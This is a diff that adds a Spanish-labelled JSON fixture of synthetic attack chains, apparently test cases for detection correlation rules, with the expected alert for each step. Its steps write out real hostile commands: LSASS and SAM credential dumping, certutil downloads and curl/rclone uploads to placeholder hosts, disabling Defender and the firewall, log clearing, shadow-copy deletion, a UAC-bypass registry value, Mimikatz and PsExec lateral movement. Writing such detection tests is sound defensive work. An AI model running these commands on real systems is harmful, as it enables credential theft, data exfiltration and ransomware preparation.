@@ -1,0 +1,544 @@
+[
+ {
+  "id": "c0a5e7d1-1a2b-4c3d-8e4f-a5b6c7d8e9f0",
+  "nombre": "Campana de robo de credenciales (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 744 C:\\Windows\\Temp\\lsass.dmp full",
+    "alertas": [
+     {
+      "id": "5b7e1f38-2c94-4d0a-b6e7-19a8c3d54f02",
+      "nombre": "Volcado de LSASS via comsvcs.dll",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass2.dmp",
+    "alertas": [
+     {
+      "id": "4f7b0d26-9e58-4c3f-a112-6b9d4e8f3c66",
+      "nombre": "Volcado de LSASS con procdump",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "reg.exe save HKLM\\SAM C:\\Users\\Public\\sam.hiv",
+    "alertas": [
+     {
+      "id": "3e6a9c15-8d47-4b2e-9f01-5a8c3d7e2b55",
+      "nombre": "Volcado del registro SAM",
+      "gravedad": "critical"
+     },
+     {
+      "id": "c0a5e7d1-1a2b-4c3d-8e4f-a5b6c7d8e9f0",
+      "nombre": "Campana de robo de credenciales",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "d1b6f8e2-2b3c-4d4e-9f50-b6c7d8e9f0a1",
+  "nombre": "Campana de intrusion completa (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "certutil.exe -urlcache -split -f https://203.0.113.10/p.exe C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "c1d24e9b-7a03-4c56-9f11-8e2b5a4d9c73",
+      "nombre": "Descarga con certutil o bitsadmin",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "schtasks.exe /create /tn \"Updater\" /sc onlogon /tr C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "e8a1c72d-4b6f-4f39-9a52-0d3b7c5f1a11",
+      "nombre": "Creacion de tarea programada",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "vssadmin.exe delete shadows /all /quiet",
+    "alertas": [
+     {
+      "id": "b8d5f6e2-0e39-4c47-9a58-2f6b0d4e7c44",
+      "nombre": "Borrado de instantaneas VSS",
+      "gravedad": "critical"
+     },
+     {
+      "id": "d1b6f8e2-2b3c-4d4e-9f50-b6c7d8e9f0a1",
+      "nombre": "Campana de intrusion completa",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "e2c7a9f3-3c4d-4e5f-a061-c7d8e9f0a1b2",
+  "nombre": "Apagon defensivo (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "powershell.exe -c Set-MpPreference -DisableRealtimeMonitoring $true",
+    "alertas": [
+     {
+      "id": "a7c4e5f1-9d28-4b36-8f47-1e5a9c3d6b33",
+      "nombre": "Manipulacion de Windows Defender",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "netsh.exe advfirewall set allprofiles state off",
+    "alertas": [
+     {
+      "id": "7cae3059-c18b-4f62-9445-9ec071bc6f99",
+      "nombre": "Desactivacion del firewall de Windows",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "wevtutil.exe cl Security",
+    "alertas": [
+     {
+      "id": "8dbf416a-d29c-4073-a556-afd182cd70aa",
+      "nombre": "Borrado de registros de eventos",
+      "gravedad": "high"
+     },
+     {
+      "id": "e2c7a9f3-3c4d-4e5f-a061-c7d8e9f0a1b2",
+      "nombre": "Apagon defensivo",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "f3d8ba64-4d5e-4f60-b172-d8e9f0a1b2c3",
+  "nombre": "Instalacion de persistencia (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN1",
+    "orden": "certutil.exe -urlcache -split -f https://203.0.113.10/p.exe C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "c1d24e9b-7a03-4c56-9f11-8e2b5a4d9c73",
+      "nombre": "Descarga con certutil o bitsadmin",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "registry.set",
+    "equipo": "LAB-SIM-CHAIN1",
+    "clave": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "valor": "OneDriveSync = C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "7d1e2f40-5a6b-4c7d-9e8f-0a1b2c3d4e5f",
+      "nombre": "Persistencia en clave Run via registro",
+      "gravedad": "high"
+     },
+     {
+      "id": "f3d8ba64-4d5e-4f60-b172-d8e9f0a1b2c3",
+      "nombre": "Instalacion de persistencia",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "5e0c7a31-6f1d-4b8e-9a52-1c3d4e5f6a70",
+  "nombre": "Robo de datos: compresion y subida (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "7za.exe a -pS3cret! C:\\Users\\Public\\staged.7z C:\\Users\\sim\\Documents",
+    "alertas": [
+     {
+      "id": "ae3ac8b8-76bf-4d9e-ba1d-2b2f5568b35e",
+      "nombre": "Compresion de datos protegida con contrasena",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "curl.exe -T C:\\Users\\Public\\staged.7z https://203.0.113.12/upload",
+    "alertas": [
+     {
+      "id": "53eeff7e-dd36-4321-b468-b2ff0365b223",
+      "nombre": "Subida de ficheros con curl o PowerShell",
+      "gravedad": "high"
+     },
+     {
+      "id": "5e0c7a31-6f1d-4b8e-9a52-1c3d4e5f6a70",
+      "nombre": "Robo de datos: compresion y subida",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "6f1d8b42-7a2e-4c9f-8b63-2d4e5f6a7b81",
+  "nombre": "Robo de datos hacia la nube (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "7za.exe a -pS3cret! C:\\Users\\Public\\staged.7z C:\\Users\\sim\\Documents",
+    "alertas": [
+     {
+      "id": "ae3ac8b8-76bf-4d9e-ba1d-2b2f5568b35e",
+      "nombre": "Compresion de datos protegida con contrasena",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "rclone.exe copy C:\\Users\\sim\\Documents remoto:bucket-datos",
+    "alertas": [
+     {
+      "id": "deba0967-c92e-4d74-bd95-a8eebdff7d1a",
+      "nombre": "Exfiltracion con rclone",
+      "gravedad": "critical"
+     },
+     {
+      "id": "6f1d8b42-7a2e-4c9f-8b63-2d4e5f6a7b81",
+      "nombre": "Robo de datos hacia la nube",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "7a2e9c53-8b3f-4da0-9c74-3e5f6a7b8c92",
+  "nombre": "Preparacion de ransomware (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "net.exe stop \"Veeam Backup Service\"",
+    "alertas": [
+     {
+      "id": "321f9cec-40b5-4f60-90ac-800775b351d4",
+      "nombre": "Detencion de servicios de copia de seguridad o de seguridad",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "vssadmin.exe delete shadows /all /quiet",
+    "alertas": [
+     {
+      "id": "b8d5f6e2-0e39-4c47-9a58-2f6b0d4e7c44",
+      "nombre": "Borrado de instantaneas VSS",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "file.write",
+    "equipo": "LAB-SIM-CHAIN2",
+    "fichero": "C:\\Users\\sim\\Documents\\HOW_TO_DECRYPT_FILES.html",
+    "alertas": [
+     {
+      "id": "b9531063-662b-4159-9b37-21bc52655ba1",
+      "nombre": "Nota de rescate escrita en disco",
+      "gravedad": "critical"
+     },
+     {
+      "id": "7a2e9c53-8b3f-4da0-9c74-3e5f6a7b8c92",
+      "nombre": "Preparacion de ransomware",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "8b3fad64-9c40-4eb1-8d85-4f6a7b8c9da3",
+  "nombre": "Webshell con reconocimiento interno (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "w3wp.exe -ap \"Sitio Web\"",
+    "alertas": []
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "cmd.exe /c whoami",
+    "alertas": [
+     {
+      "id": "ca55c08b-ae3e-4e55-a2b0-32bc8c383187",
+      "nombre": "Proceso hijo de un servidor web o de base de datos",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "net.exe group \"Domain Admins\" /domain",
+    "alertas": [
+     {
+      "id": "a1b2c3d4-000a-4a0a-9e0a-0a0a0a0a0a0a",
+      "nombre": "Reconocimiento de dominio con comandos net/nltest",
+      "gravedad": "medium"
+     },
+     {
+      "id": "8b3fad64-9c40-4eb1-8d85-4f6a7b8c9da3",
+      "nombre": "Webshell con reconocimiento interno",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "9c40be75-ad51-4fc2-9e96-5a7b8c9daeb4",
+  "nombre": "Credenciales robadas y movimiento lateral (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "powershell.exe -c Invoke-Mimikatz -DumpCreds",
+    "alertas": [
+     {
+      "id": "a1b2c3d4-0001-4a01-9e01-010101010101",
+      "nombre": "Herramienta de volcado Mimikatz",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "psexec.exe \\\\LAB-SIM-TARGET -accepteula -c C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "afd1638c-f4be-4295-c778-cfa36a4ef92c",
+      "nombre": "Movimiento lateral con PsExec",
+      "gravedad": "high"
+     },
+     {
+      "id": "9c40be75-ad51-4fc2-9e96-5a7b8c9daeb4",
+      "nombre": "Credenciales robadas y movimiento lateral",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "ad51cf86-be62-40d3-8fa7-6b8c9daebfc5",
+  "nombre": "Escalada y volcado de credenciales (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "registry.set",
+    "equipo": "LAB-SIM-CHAIN2",
+    "clave": "HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command",
+    "valor": "(predeterminado) = cmd.exe /c C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "1039ed0d-bec2-47ce-a651-9395cb069219",
+      "nombre": "Bypass de UAC con fodhelper o computerdefaults",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 744 C:\\Windows\\Temp\\lsass.dmp full",
+    "alertas": [
+     {
+      "id": "5b7e1f38-2c94-4d0a-b6e7-19a8c3d54f02",
+      "nombre": "Volcado de LSASS via comsvcs.dll",
+      "gravedad": "critical"
+     },
+     {
+      "id": "ad51cf86-be62-40d3-8fa7-6b8c9daebfc5",
+      "nombre": "Escalada y volcado de credenciales",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "be62d097-cf73-41e4-90b8-7c9daebfc0d6",
+  "nombre": "Documento malicioso con descarga (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "winword.exe /q /n factura.docm",
+    "alertas": []
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "cmd.exe /c C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "b2c3d4e5-0005-4b05-9e05-050505050505",
+      "nombre": "Editor de Office lanzando un interprete",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-CHAIN2",
+    "orden": "certutil.exe -urlcache -split -f https://203.0.113.10/s.exe C:\\Users\\Public\\s.exe",
+    "alertas": [
+     {
+      "id": "c1d24e9b-7a03-4c56-9f11-8e2b5a4d9c73",
+      "nombre": "Descarga con certutil o bitsadmin",
+      "gravedad": "high"
+     },
+     {
+      "id": "be62d097-cf73-41e4-90b8-7c9daebfc0d6",
+      "nombre": "Documento malicioso con descarga",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "f67024c5-e409-4ca3-bc0e-ab04b860ec68",
+  "nombre": "Credenciales y ejecucion remota en varios equipos (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-LAT1",
+    "orden": "powershell.exe -c Invoke-Mimikatz -DumpCreds",
+    "alertas": [
+     {
+      "id": "a1b2c3d4-0001-4a01-9e01-010101010101",
+      "nombre": "Herramienta de volcado Mimikatz",
+      "gravedad": "critical"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-LAT2",
+    "orden": "psexec.exe \\\\LAB-SIM-LAT2 -accepteula -c C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "afd1638c-f4be-4295-c778-cfa36a4ef92c",
+      "nombre": "Movimiento lateral con PsExec",
+      "gravedad": "high"
+     },
+     {
+      "id": "f67024c5-e409-4ca3-bc0e-ab04b860ec68",
+      "nombre": "Credenciales y ejecucion remota en varios equipos",
+      "gravedad": "critical"
+     }
+    ]
+   }
+  ]
+ },
+ {
+  "id": "448e51d0-d4c3-441b-bbf4-82144fd71276",
+  "nombre": "Cuenta saltando entre equipos (sintetico)",
+  "cumple": true,
+  "pasos": [
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-LAT3",
+    "orden": "psexec.exe \\\\LAB-SIM-LAT3 -accepteula -c C:\\Users\\Public\\p.exe",
+    "alertas": [
+     {
+      "id": "afd1638c-f4be-4295-c778-cfa36a4ef92c",
+      "nombre": "Movimiento lateral con PsExec",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-LAT4",
+    "orden": "wmic.exe /node:LAB-SIM-LAT4 process call create \"cmd.exe\"",
+    "alertas": [
+     {
+      "id": "f3b2d98e-7c15-4a58-8e0a-2c4d6e8f0b22",
+      "nombre": "Ejecucion de procesos via WMI",
+      "gravedad": "high"
+     }
+    ]
+   },
+   {
+    "tipo": "process.create",
+    "equipo": "LAB-SIM-LAT5",
+    "orden": "winrs.exe -r:LAB-SIM-LAT5 whoami",
+    "alertas": [
+     {
+      "id": "94e4f915-b57c-43ef-90d1-6692d89d64a9",
+      "nombre": "Ejecucion remota con WinRM o PowerShell Remoting",
+      "gravedad": "medium"
+     },
+     {
+      "id": "448e51d0-d4c3-441b-bbf4-82144fd71276",
+      "nombre": "Cuenta saltando entre equipos",
+      "gravedad": "high"
+     }
+    ]
+   }
+  ]
+ }
+]
